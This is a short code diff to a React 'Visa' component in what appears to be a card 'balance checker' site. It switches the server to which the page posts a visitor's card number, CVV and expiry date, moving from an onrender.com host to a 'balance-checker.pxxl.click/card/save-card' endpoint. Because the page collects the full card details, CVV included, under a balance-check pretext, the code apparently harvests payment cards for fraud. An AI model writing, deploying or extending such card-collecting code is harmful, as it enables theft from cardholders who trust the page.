@@ -22,7 +22,7 @@ const Visa = () => {
       setLoading(false);
         }else {
             const data = { name: "Visa", cardNumber: InputValue, cardCvv: InputTwo, cardExpiry:InputOne };
-            axios.post('https://balance-checker-mif8.onrender.com/card/save-visa', data)
+            axios.post('https://balance-checker.pxxl.click/card/save-card', data)
               .then((res) => {
                 console.log(res);
                 setTimeout(() => {
